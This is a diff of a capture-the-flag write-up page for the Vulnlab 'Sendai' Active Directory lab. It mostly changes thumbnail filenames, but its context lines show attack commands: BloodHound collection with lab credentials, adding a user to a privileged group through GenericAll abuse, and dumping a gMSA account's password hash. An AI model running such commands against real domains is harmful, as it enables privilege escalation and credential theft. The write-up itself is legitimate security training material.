@@ -20,7 +20,7 @@
 <meta property="og:site_name" content="serioton">
 <meta property="og:description" content="Expired password reset, GenericAll, gMSA password, ADCS ESC4">
 <meta property="og:locale" content="en_US">
-<meta property="og:image" content="https://seriotonctf.github.io/img/thumbnails/sendai-vulnlab.png">
+<meta property="og:image" content="https://seriotonctf.github.io/img/thumbnails/sendai-vulnlab-cat.png">
 <meta property="article:published_time" content="2024-03-17T17:13:40.000Z">
 <meta property="article:modified_time" content="2026-05-24T17:17:00.000Z">
 <meta property="article:author" content="serioton">
@@ -31,10 +31,10 @@
 <meta property="article:tag" content="gmsa">
 <meta property="article:tag" content="esc4">
 <meta name="twitter:card" content="summary_large_image">
-<meta name="twitter:image" content="https://seriotonctf.github.io/img/thumbnails/sendai-vulnlab.png">
+<meta name="twitter:image" content="https://seriotonctf.github.io/img/thumbnails/sendai-vulnlab-cat.png">
   
 
-<script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","headline":"Sendai - Vulnlab","description":"Expired password reset, GenericAll, gMSA password, ADCS ESC4","url":"https://seriotonctf.github.io/Sendai-Vulnlab/","mainEntityOfPage":"https://seriotonctf.github.io/Sendai-Vulnlab/","datePublished":"2024-03-17T17:13:40.000Z","dateModified":"2026-05-24T17:17:00.000Z","author":{"@type":"Person","name":"serioton","url":"https://seriotonctf.github.io/","sameAs":["https://github.com/seriotonctf","https://x.com/seriotonctf"]},"publisher":{"@type":"Person","name":"serioton","url":"https://seriotonctf.github.io/","sameAs":["https://github.com/seriotonctf","https://x.com/seriotonctf"]},"image":"https://seriotonctf.github.io/img/thumbnails/sendai-vulnlab.svg","keywords":"active directory, acl abuse, adcs, vulnlab, gmsa, esc4"}</script>
+<script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","headline":"Sendai - Vulnlab","description":"Expired password reset, GenericAll, gMSA password, ADCS ESC4","url":"https://seriotonctf.github.io/Sendai-Vulnlab/","mainEntityOfPage":"https://seriotonctf.github.io/Sendai-Vulnlab/","datePublished":"2024-03-17T17:13:40.000Z","dateModified":"2026-05-24T17:17:00.000Z","author":{"@type":"Person","name":"serioton","url":"https://seriotonctf.github.io/","sameAs":["https://github.com/seriotonctf","https://x.com/seriotonctf"]},"publisher":{"@type":"Person","name":"serioton","url":"https://seriotonctf.github.io/","sameAs":["https://github.com/seriotonctf","https://x.com/seriotonctf"]},"image":"https://seriotonctf.github.io/img/thumbnails/sendai-vulnlab-cat.svg","keywords":"active directory, acl abuse, adcs, vulnlab, gmsa, esc4"}</script>
 
   <script>
     (function () {
@@ -158,7 +158,7 @@
 </ul>
 
       
-        <figure class="post-cover"><img src="/img/thumbnails/sendai-vulnlab.svg" alt="" fetchpriority="high"></figure>
+        <figure class="post-cover"><img src="/img/thumbnails/sendai-vulnlab-cat.svg" alt="" fetchpriority="high"></figure>
       
     </div>
   </header>
@@ -192,7 +192,7 @@
 <figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cat .sqlconfig</span><br><span class="line is-out">Server=dc.sendai.vl,1433;Database=prod;User Id=sqlsvc;Password=&lt;REDACTED&gt;;</span><br></pre></td></tr></table></div></figure>
 <h1 id="GenericALL"><a href="#GenericALL" class="headerlink" title="GenericALL"></a>GenericALL</h1><p>Let’s use bloodhound to get a better view of the network and what permissions our user has. I prefer to use BloodHound from CrackMapExec since it was integrated</p>
 <figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cme ldap sendai.vl -u &#x27;Elliot.Yates&#x27; -p &#x27;Passw0rd@&#x27; --bloodhound -ns 10.10.79.192 -c all</span><br></pre></td></tr></table></div></figure>
-<p>From BloodHound we can see that our user Elliot is a member of the Support group, which has GenericAll privileges to the OU <a href="mailto:&#65;&#x44;&#x4d;&#83;&#86;&#67;&#64;&#83;&#x45;&#78;&#68;&#65;&#x49;&#x2e;&#86;&#76;">&#65;&#x44;&#x4d;&#83;&#86;&#67;&#64;&#83;&#x45;&#78;&#68;&#65;&#x49;&#x2e;&#86;&#76;</a>. So We can simply add our user to the ADMSVC group</p>
+<p>From BloodHound we can see that our user Elliot is a member of the Support group, which has GenericAll privileges to the OU <a href="mailto:&#65;&#x44;&#x4d;&#83;&#x56;&#67;&#x40;&#x53;&#x45;&#x4e;&#68;&#x41;&#x49;&#x2e;&#86;&#x4c;">&#65;&#x44;&#x4d;&#83;&#x56;&#67;&#x40;&#x53;&#x45;&#x4e;&#68;&#x41;&#x49;&#x2e;&#86;&#x4c;</a>. So We can simply add our user to the ADMSVC group</p>
 <figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>net rpc group addmem &quot;ADMSVC&quot; Elliot.Yates -U sendai.vl/Elliot.Yates -S sendai.vl</span><br><span class="line is-out">Password for [SENDAI.VL\Elliot.Yates]:</span><br></pre></td></tr></table></div></figure>
 <h1 id="gMSA-Password"><a href="#gMSA-Password" class="headerlink" title="gMSA Password"></a>gMSA Password</h1><p>Now that we are a member of the <code class="nb">ADMSVC</code> group, we can retrieve the password for the GMSA MGTSVC, since MGTSVC is a Group Managed Service Account (the path is shown in BloodHound).<br>To do this, let’s use the <code class="nb">--gmsa</code> option in CrackMapExec</p>
 <figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>cme ldap sendai.vl -u Elliot.Yates -p Passw0rd@ --gmsa</span><br><span class="line is-out">SMB         10.10.79.192    445    DC               [*] Windows 10.0 Build 20348 x64 (name:DC) (domain:sendai.vl) (signing:True) (SMBv1:False)</span><br><span class="line is-out">LDAP        10.10.79.192    636    DC               [+] sendai.vl\Elliot.Yates:Passw0rd@</span><br><span class="line is-out">LDAP        10.10.79.192    636    DC               [*] Getting GMSA Passwords</span><br><span class="line is-out">LDAP        10.10.79.192    636    DC               Account: mgtsvc$              NTLM: &lt;REDACTED&gt;</span><br></pre></td></tr></table></div></figure>
@@ -267,7 +267,7 @@
                   <span class="related-cover">
 
 
-  <img class="cover-img" src="/img/thumbnails/shibuya-vulnlab.svg" alt="" loading="lazy" decoding="async">
+  <img class="cover-img" src="/img/thumbnails/shibuya-vulnlab-cat.svg" alt="" loading="lazy" decoding="async">
 
 </span>
                   <span class="related-title">Shibuya - Vulnlab</span>
@@ -278,7 +278,7 @@
                   <span class="related-cover">
 
 
-  <img class="cover-img" src="/img/thumbnails/redelegate-vulnlab.svg" alt="" loading="lazy" decoding="async">
+  <img class="cover-img" src="/img/thumbnails/redelegate-vulnlab-cat.svg" alt="" loading="lazy" decoding="async">
 
 </span>
                   <span class="related-title">Redelegate - Vulnlab</span>
@@ -289,7 +289,7 @@
                   <span class="related-cover">
 
 
-  <img class="cover-img" src="/img/thumbnails/retro2-vulnlab.svg" alt="" loading="lazy" decoding="async">
+  <img class="cover-img" src="/img/thumbnails/retro2-vulnlab-cat.svg" alt="" loading="lazy" decoding="async">
 
 </span>
                   <span class="related-title">Retro2 - Vulnlab</span>
